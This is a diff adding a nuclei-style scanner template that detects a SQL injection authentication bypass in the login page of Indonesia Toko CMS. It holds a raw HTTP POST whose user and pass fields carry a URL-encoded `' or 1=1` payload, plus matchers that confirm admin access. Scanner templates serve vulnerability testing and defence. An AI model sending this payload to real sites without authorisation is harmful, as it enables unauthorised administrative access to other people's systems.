@@ -1,0 +1,35 @@
+id: indonasia-toko-cms-sql
+name: Indonasia Toko CMS - SQL Injection
+author: r3Y3r53
+severity: high
+description: Indonesia Toko CMS is susceptible to SQL Injection in its login system, enabling attackers to exploit vulnerabilities and bypass authentication by injecting malicious SQL code.
+tags:
+- sqli
+- toko
+- cms
+- vuln
+- nuclei
+references:
+- https://cxsecurity.com/issue/WLB-2019030008
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /index.php?mnu=login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    user=%27+or+1%3D1+limit+1+--+-%2B&pass=%27+or+1%3D1+limit+1+--+-%2B&Login=Login'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - alert('Administrator
+  - type: status
+    status:
+    - 200
